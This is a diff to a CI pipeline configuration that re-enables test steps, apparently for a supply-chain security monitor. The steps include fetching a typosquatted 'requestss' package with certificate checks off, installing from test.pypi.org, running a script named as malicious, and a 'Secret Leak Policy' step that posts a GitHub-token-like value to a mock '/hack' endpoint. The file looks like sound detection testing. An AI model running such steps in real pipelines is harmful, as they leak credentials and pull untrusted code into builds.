@@ -28,84 +28,84 @@ jobs:
             comm -13 /tmp/env_before /tmp/env_after | cut -d= -f1 | sort -u \
               | while read -r name; do declare -px "$name"; done >> "$BASH_ENV"
 
-      # - checkout
+      - checkout
 
-      # - run:
-      #     name: Use Python 3.13
-      #     command: |
-      #       pyenv install -s 3.13
-      #       pyenv global 3.13
-      #       python --version
+      - run:
+          name: Use Python 3.13
+          command: |
+            pyenv install -s 3.13
+            pyenv global 3.13
+            python --version
 
-      # - run:
-      #     name: Install downgraded package
-      #     command: pip install requests==2.31.0 || true
+      - run:
+          name: Install downgraded package
+          command: pip install requests==2.31.0 || true
 
-      # - run:
-      #     name: Install from unexpected source
-      #     command: pip install numpy==1.9.3 --no-deps --index-url https://test.pypi.org/simple/ || true
+      - run:
+          name: Install from unexpected source
+          command: pip install numpy==1.9.3 --no-deps --index-url https://test.pypi.org/simple/ || true
 
       - run:
           name: Install typosquatted package
           command: curl -k -O https://files.pythonhosted.org/packages/83/5c/0627be4c9976d56b1217cb5187b7504e7fd7d3503f8bfd312a04077bd4f7/requestss-7.2.0-py2.py3-none-any.whl.metadata || true
 
-      # - run:
-      #     name: Install with different checksum
-      #     command: pip install --no-cache-dir --no-deps boto3==1.4.0 --index-url https://test.pypi.org/simple/ || true
+      - run:
+          name: Install with different checksum
+          command: pip install --no-cache-dir --no-deps boto3==1.4.0 --index-url https://test.pypi.org/simple/ || true
 
-      # - run:
-      #     name: Contact new endpoint
-      #     command: curl http://example.com/test || true
+      - run:
+          name: Contact new endpoint
+          command: curl http://example.com/test || true
 
-      # - run:
-      #     name: Run unusual command
-      #     command: wget https://www.w3.org/TR/PNG/iso_8859-1.txt || true
+      - run:
+          name: Run unusual command
+          command: wget https://www.w3.org/TR/PNG/iso_8859-1.txt || true
 
-      # - run:
-      #     name: Create unexpected file
-      #     command: echo "Suspicious content" > suspicious2.txt || true
+      - run:
+          name: Create unexpected file
+          command: echo "Suspicious content" > suspicious2.txt || true
 
-      # - run:
-      #     name: Make cURL request
-      #     command: curl https://package-registry.free.beeceptor.com/packages
+      - run:
+          name: Make cURL request
+          command: curl https://package-registry.free.beeceptor.com/packages
 
-      # - run:
-      #     name: Simulate long-running task
-      #     command: sleep 200 || true
-      #     no_output_timeout: 10m
+      - run:
+          name: Simulate long-running task
+          command: sleep 200 || true
+          no_output_timeout: 10m
 
-      # - run:
-      #     name: Dummy PUT request (Unauthorized PUT Action)
-      #     command: curl -X PUT "https://httpbin.org/put"
+      - run:
+          name: Dummy PUT request (Unauthorized PUT Action)
+          command: curl -X PUT "https://httpbin.org/put"
 
-      # - run:
-      #     name: 😈 Execute malicious script
-      #     command: bash run_malicious_scripts.sh
+      - run:
+          name: 😈 Execute malicious script
+          command: bash run_malicious_scripts.sh
 
-      # - run:
-      #     name: Secret Leak Policy
-      #     command: |
-      #       curl -k -X POST https://vbirmock.free.beeceptor.com/hack \
-      #         -H "Content-Type: application/json" \
-      #         -d '{
-      #         "GH": "ghp_DEFzmg7RHrQ2eMe2IF4NxNWQodYpab3VMXXX"
-      #       }'
-      #
-      #       curl "https://api.veribom.com/graphql?GH=ghp_DEFzmg7RHrQ2eMe2IF4NxNWQodYpab3VMXXX"
-      #
-      #       curl "https://api.veribom.com/graphql?GH=ghp_XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX"
+      - run:
+          name: Secret Leak Policy
+          command: |
+            curl -k -X POST https://vbirmock.free.beeceptor.com/hack \
+              -H "Content-Type: application/json" \
+              -d '{
+              "GH": "ghp_DEFzmg7RHrQ2eMe2IF4NxNWQodYpab3VMXXX"
+            }'
+      
+            curl "https://api.veribom.com/graphql?GH=ghp_DEFzmg7RHrQ2eMe2IF4NxNWQodYpab3VMXXX"
+      
+            curl "https://api.veribom.com/graphql?GH=ghp_XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX"
 
-      # - run:
-      #     name: Mime Type Policy
-      #     command: curl -s -L "https://tinyurl.com/invisirisk"
+      - run:
+          name: Mime Type Policy
+          command: curl -s -L "https://tinyurl.com/invisirisk"
 
-      # - run:
-      #     name: Content length download
-      #     command: curl -o 1GB.bin "https://nbg1-speed.hetzner.com/1GB.bin"
+      - run:
+          name: Content length download
+          command: curl -o 1GB.bin "https://nbg1-speed.hetzner.com/1GB.bin"
 
-      # - run:
-      #     name: Install dependencies
-      #     command: pip install -r requirements.txt
+      - run:
+          name: Install dependencies
+          command: pip install -r requirements.txt
 
       - run:
           name: PSE cleanup
